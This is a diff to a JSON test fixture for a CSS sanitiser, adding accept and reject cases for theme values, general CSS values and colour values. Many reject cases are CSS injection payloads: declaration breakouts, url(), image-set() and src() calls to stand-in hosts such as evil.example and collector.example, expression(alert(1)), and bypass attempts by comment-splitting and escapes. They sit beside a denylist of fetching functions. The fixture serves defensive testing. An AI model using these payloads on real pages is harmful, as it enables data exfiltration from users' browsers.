@@ -587,11 +587,6 @@
           "id": "theme-nongoal-unbalanced-quote",
           "input": "\"red",
           "why": "An unbalanced quote opens a CSS string that ends, as a bad string, at the end of its line; the parser then drops that declaration and the one after it. It cannot leave the rule, the element or reach the network, so the floor, which bounds what a value can REACH, does not refuse it. A theme carrying it loses a neighbouring token, which is a rendering defect. Recorded, not asserted."
-        },
-        {
-          "id": "theme-nongoal-image-set",
-          "input": "image-set(\"https://evil.example/x\" 1x)",
-          "why": "`url(` is refused by name; `image-set(` with a string is a second fetching spelling the denylist does not name. Every theme variable is consumed by a colour or dimension property, where an image value is invalid at computed-value time and nothing is fetched. A host whose own stylesheet reads a theme variable in an image-accepting property needs a positive grammar for that slot. Recorded, not asserted."
         }
       ],
       "cases": [
@@ -809,6 +804,447 @@
             "--fuaran-space-md: clamp(0.5rem, 1vw, 1rem);"
           ],
           "note": "The same, with commas."
+        },
+        {
+          "id": "theme-image-set",
+          "target": "every-slot",
+          "input": "image-set(\"https://evil.example/x\" 1x)",
+          "invariant": "inert",
+          "forbiddenPattern": [
+            "image-set\\s*\\(",
+            "evil\\.example"
+          ],
+          "required": [
+            ":root {",
+            "--fuaran-font-weight-regular: 400;"
+          ],
+          "note": "image-set( is refused by the shared CSS grammar."
+        },
+        {
+          "id": "theme-unbalanced-bracket",
+          "target": "length",
+          "input": "calc(1px",
+          "invariant": "inert",
+          "forbiddenPattern": [
+            "calc\\s*\\("
+          ],
+          "required": [
+            ":root {",
+            "--fuaran-font-weight-regular: 400;"
+          ],
+          "note": "An unclosed bracket in a stylesheet swallows following declarations and is refused by the shared CSS grammar."
+        }
+      ]
+    },
+    {
+      "id": "css-value",
+      "section": "WIRE_FORMAT.md §22",
+      "slot": "cssValue",
+      "description": "Shared emission-grammar verdicts for arbitrary CSS declaration values (`isSafeCssValue`): rejects control bytes, declaration/rule breakouts, CSS escapes, CSS comments (`/*`), exfiltration/execution functions (`url(`, `expression(`, `image-set(`, `src(`, `cross-fade(`) case-insensitively and across whitespace, and unbalanced `(`, `[`, `{` brackets, while admitting legitimate layout and custom-property values.",
+      "cases": [
+        {
+          "id": "css-reject-semicolon",
+          "input": "1fr;background:url(https://collector.example/?d=x)",
+          "invariant": "reject",
+          "note": "Semicolon ends the declaration and opens another."
+        },
+        {
+          "id": "css-reject-braces",
+          "input": "a}b{color:red",
+          "invariant": "reject",
+          "note": "Braces close or open a stylesheet rule."
+        },
+        {
+          "id": "css-reject-escape-semicolon",
+          "input": "a\\3b b",
+          "invariant": "reject",
+          "note": "Backslash introduces a CSS escape."
+        },
+        {
+          "id": "css-reject-url-spaced-upper",
+          "input": "URL ( https://evil.example/x )",
+          "invariant": "reject",
+          "note": "Case-insensitive and whitespace-tolerant url( check."
+        },
+        {
+          "id": "css-reject-expression",
+          "input": "expression(alert(1))",
+          "invariant": "reject",
+          "note": "Legacy script-execution function."
+        },
+        {
+          "id": "css-reject-image-set",
+          "input": "image-set(\"https://evil/x\")",
+          "invariant": "reject",
+          "note": "image-set() can fetch remote URLs without url()."
+        },
+        {
+          "id": "css-reject-image-set-spaced-upper",
+          "input": "IMAGE-SET\n( \"https://evil/x\" 1x )",
+          "invariant": "reject",
+          "note": "Case-insensitive and whitespace-tolerant image-set( check."
+        },
+        {
+          "id": "css-reject-image-set-escaped",
+          "input": "i\\mage-set(\"https://evil/x\")",
+          "invariant": "reject",
+          "note": "CSS escape inside image-set( is rejected."
+        },
+        {
+          "id": "css-reject-src",
+          "input": "src(\"https://evil/x\")",
+          "invariant": "reject",
+          "note": "CSS src() function fetches remote URLs."
+        },
+        {
+          "id": "css-reject-src-spaced-upper",
+          "input": "SRC (\"https://evil/x\")",
+          "invariant": "reject",
+          "note": "Case-insensitive and whitespace-tolerant src( check."
+        },
+        {
+          "id": "css-reject-cross-fade",
+          "input": "cross-fade(50% #fff, #000)",
+          "invariant": "reject",
+          "note": "cross-fade() is refused."
+        },
+        {
+          "id": "css-reject-cross-fade-spaced-upper",
+          "input": "Cross-Fade\t(50% #fff, #000)",
+          "invariant": "reject",
+          "note": "Case-insensitive and whitespace-tolerant cross-fade( check."
+        },
+        {
+          "id": "css-reject-unclosed-comment",
+          "input": "red /* unclosed",
+          "invariant": "reject",
+          "note": "Unclosed CSS comment swallows trailing declarations."
+        },
+        {
+          "id": "css-reject-comment-bypass",
+          "input": "u/*x*/rl(https://evil/x)",
+          "invariant": "reject",
+          "note": "Comment-split function name is rejected by /* refusal."
+        },
+        {
+          "id": "css-reject-unclosed-paren",
+          "input": "calc(1px",
+          "invariant": "reject",
+          "note": "Unclosed parenthesis swallows following declarations in a stylesheet."
+        },
+        {
+          "id": "css-reject-stray-close-paren",
+          "input": "1px)",
+          "invariant": "reject",
+          "note": "Stray closing parenthesis."
+        },
+        {
+          "id": "css-reject-unclosed-square",
+          "input": "[col-start 1fr",
+          "invariant": "reject",
+          "note": "Unclosed square bracket."
+        },
+        {
+          "id": "css-reject-stray-close-square",
+          "input": "col-end] 1fr",
+          "invariant": "reject",
+          "note": "Stray closing square bracket."
+        },
+        {
+          "id": "css-reject-mismatched-brackets",
+          "input": "([1fr)]",
+          "invariant": "reject",
+          "note": "Crossed/mismatched bracket nesting."
+        },
+        {
+          "id": "css-accept-empty",
+          "input": "",
+          "invariant": "accept",
+          "note": "Empty CSS value is safe."
+        },
+        {
+          "id": "css-accept-track-list",
+          "input": "1fr 2fr auto",
+          "invariant": "accept",
+          "note": "Ordinary grid track list."
+        },
+        {
+          "id": "css-accept-repeat-minmax",
+          "input": "repeat(auto-fit, minmax(150px, 1fr))",
+          "invariant": "accept",
+          "note": "Nested balanced parentheses."
+        },
+        {
+          "id": "css-accept-clamp",
+          "input": "clamp(1rem, 2vw, 3rem)",
+          "invariant": "accept",
+          "note": "Allowed CSS function."
+        },
+        {
+          "id": "css-accept-named-grid-lines",
+          "input": "[col-start] 1fr [col-end]",
+          "invariant": "accept",
+          "note": "Balanced square brackets for named grid lines."
+        },
+        {
+          "id": "css-accept-oklch-slash",
+          "input": "oklch(0.62 0.19 259.8 / 1)",
+          "invariant": "accept",
+          "note": "Lone alpha slash is not a comment."
+        },
+        {
+          "id": "css-accept-var-fallback",
+          "input": "var(--fuaran-space-md, 1rem)",
+          "invariant": "accept",
+          "note": "Custom property fallback expression."
+        }
+      ]
+    },
+    {
+      "id": "paint-value",
+      "section": "WIRE_FORMAT.md §22",
+      "slot": "paint",
+      "description": "Shared closed colour/paint grammar (`isColourValue`): admits hex colours, bare CSS colour idents, single closed colour-function calls, and closed `var(--fuaran-<ident>)` references (with optional single non-`var` literal `isColourValue` fallback), while rejecting paint-server URLs, exfiltration functions, CSS escapes, comments, trailing/multi-token expressions, and arbitrary or nested `var(...)`.",
+      "cases": [
+        {
+          "id": "paint-reject-url",
+          "input": "url(https://collector.example/x)",
+          "invariant": "reject",
+          "note": "Paint-server URL fetches on render."
+        },
+        {
+          "id": "paint-reject-image-set",
+          "input": "image-set(\"https://evil/x\")",
+          "invariant": "reject",
+          "note": "image-set() is rejected."
+        },
+        {
+          "id": "paint-reject-src",
+          "input": "src(\"https://evil/x\")",
+          "invariant": "reject",
+          "note": "src() is rejected."
+        },
+        {
+          "id": "paint-reject-cross-fade",
+          "input": "cross-fade(50% red, blue)",
+          "invariant": "reject",
+          "note": "cross-fade() is rejected."
+        },
+        {
+          "id": "paint-reject-unclosed-comment",
+          "input": "red /* unclosed",
+          "invariant": "reject",
+          "note": "Comment opener is rejected."
+        },
+        {
+          "id": "paint-reject-multitoken-image-set",
+          "input": "rgb(0,0,0) image-set(\"https://evil/x\")",
+          "invariant": "reject",
+          "note": "Multi-token colour expression followed by image-set() is rejected."
+        },
+        {
+          "id": "paint-reject-multitoken-rgb",
+          "input": "rgb(0,0,0) rgb(1,1,1)",
+          "invariant": "reject",
+          "note": "Multiple colour function calls in one value are rejected."
+        },
+        {
+          "id": "paint-reject-trailing-ident",
+          "input": "rgb(0,0,0) red",
+          "invariant": "reject",
+          "note": "Trailing token after colour function call is rejected."
+        },
+        {
+          "id": "paint-reject-unclosed-paren",
+          "input": "rgb(0,0,0",
+          "invariant": "reject",
+          "note": "Unclosed parenthesis is rejected."
+        },
+        {
+          "id": "paint-reject-escape",
+          "input": "\\72ed",
+          "invariant": "reject",
+          "note": "CSS escape in paint value is rejected."
+        },
+        {
+          "id": "paint-reject-var-arbitrary",
+          "input": "var(--evil)",
+          "invariant": "reject",
+          "note": "Custom properties outside --fuaran-* are rejected."
+        },
+        {
+          "id": "paint-reject-var-arbitrary-with-fallback",
+          "input": "var(--evil, red)",
+          "invariant": "reject",
+          "note": "Non---fuaran-* custom property with valid fallback is still rejected."
+        },
+        {
+          "id": "paint-reject-var-empty-ident",
+          "input": "var(--fuaran-)",
+          "invariant": "reject",
+          "note": "Empty ident after --fuaran- is rejected."
+        },
+        {
+          "id": "paint-reject-var-uppercase-ident",
+          "input": "var(--fuaran-Accent)",
+          "invariant": "reject",
+          "note": "Ident must match lowercase [a-z0-9-]+."
+        },
+        {
+          "id": "paint-reject-var-underscore-ident",
+          "input": "var(--fuaran-a_b)",
+          "invariant": "reject",
+          "note": "Underscore is outside [a-z0-9-]+."
+        },
+        {
+          "id": "paint-reject-var-nested-fuaran",
+          "input": "var(--fuaran-a, var(--fuaran-b))",
+          "invariant": "reject",
+          "note": "Nested var() in fallback is rejected."
+        },
+        {
+          "id": "paint-reject-var-nested-evil",
+          "input": "var(--fuaran-a, var(--evil))",
+          "invariant": "reject",
+          "note": "Nested var(--evil) in fallback is rejected."
+        },
+        {
+          "id": "paint-reject-var-nested-in-rgb",
+          "input": "rgb(var(--evil), 0, 0)",
+          "invariant": "reject",
+          "note": "Nested var() inside colour function is rejected."
+        },
+        {
+          "id": "paint-reject-var-fallback-url",
+          "input": "var(--fuaran-a, url(https://evil/x))",
+          "invariant": "reject",
+          "note": "url() fallback is rejected."
+        },
+        {
+          "id": "paint-reject-var-fallback-image-set",
+          "input": "var(--fuaran-a, image-set(\"https://evil/x\"))",
+          "invariant": "reject",
+          "note": "image-set() fallback is rejected."
+        },
+        {
+          "id": "paint-reject-var-fallback-noncolour",
+          "input": "var(--fuaran-a, 1px)",
+          "invariant": "reject",
+          "note": "Non-colour fallback is rejected."
+        },
+        {
+          "id": "paint-reject-var-empty-fallback",
+          "input": "var(--fuaran-a, )",
+          "invariant": "reject",
+          "note": "Empty fallback after comma is rejected."
+        },
+        {
+          "id": "paint-reject-var-two-fallbacks",
+          "input": "var(--fuaran-a, red, blue)",
+          "invariant": "reject",
+          "note": "More than one fallback expression is rejected."
+        },
+        {
+          "id": "paint-reject-var-trailing-token",
+          "input": "var(--fuaran-a) red",
+          "invariant": "reject",
+          "note": "Trailing token after var() is rejected."
+        },
+        {
+          "id": "paint-reject-var-trailing-call",
+          "input": "var(--fuaran-a) image-set(\"x\")",
+          "invariant": "reject",
+          "note": "Trailing function call after var() is rejected."
+        },
+        {
+          "id": "paint-reject-var-spaced-paren",
+          "input": "var (--fuaran-a)",
+          "invariant": "reject",
+          "note": "Whitespace between var and ( is not a valid CSS var() token."
+        },
+        {
+          "id": "paint-accept-hex-short",
+          "input": "#39c",
+          "invariant": "accept",
+          "note": "3-digit hex colour."
+        },
+        {
+          "id": "paint-accept-hex-long",
+          "input": "#336699",
+          "invariant": "accept",
+          "note": "6-digit hex colour."
+        },
+        {
+          "id": "paint-accept-hex-alpha",
+          "input": "#336699ff",
+          "invariant": "accept",
+          "note": "8-digit hex colour."
+        },
+        {
+          "id": "paint-accept-named",
+          "input": "steelblue",
+          "invariant": "accept",
+          "note": "Named CSS colour ident."
+        },
+        {
+          "id": "paint-accept-keyword",
+          "input": "currentColor",
+          "invariant": "accept",
+          "note": "CSS colour keyword ident."
+        },
+        {
+          "id": "paint-accept-rgb",
+          "input": "rgb(1 2 3)",
+          "invariant": "accept",
+          "note": "Closed colour function."
+        },
+        {
+          "id": "paint-accept-oklch",
+          "input": "oklch(0.62 0.19 259.8 / 1)",
+          "invariant": "accept",
+          "note": "Closed oklch colour function."
+        },
+        {
+          "id": "paint-accept-var-simple",
+          "input": "var(--fuaran-tone-brand-bg)",
+          "invariant": "accept",
+          "note": "Closed --fuaran-* theme paint reference."
+        },
+        {
+          "id": "paint-accept-var-digits",
+          "input": "var(--fuaran-chart-series-1)",
+          "invariant": "accept",
+          "note": "Digits and hyphens in --fuaran-* ident."
+        },
+        {
+          "id": "paint-accept-var-spaced",
+          "input": "var( --fuaran-accent )",
+          "invariant": "accept",
+          "note": "Whitespace inside var() parens."
+        },
+        {
+          "id": "paint-accept-var-fallback-hex",
+          "input": "var(--fuaran-tone-brand-bg, #3730a3)",
+          "invariant": "accept",
+          "note": "Closed var() with hex fallback."
+        },
+        {
+          "id": "paint-accept-var-fallback-named",
+          "input": "var(--fuaran-tone-brand-bg, currentColor)",
+          "invariant": "accept",
+          "note": "Closed var() with named keyword fallback."
+        },
+        {
+          "id": "paint-accept-var-fallback-rgb",
+          "input": "var(--fuaran-tone-brand-bg, rgb(1, 2, 3))",
+          "invariant": "accept",
+          "note": "Closed var() with rgb() fallback containing internal commas."
+        },
+        {
+          "id": "paint-accept-var-fallback-oklch",
+          "input": "var(--fuaran-tone-brand-bg, oklch(0.62 0.19 259.8 / 0.8))",
+          "invariant": "accept",
+          "note": "Closed var() with oklch() fallback."
         }
       ]
     }
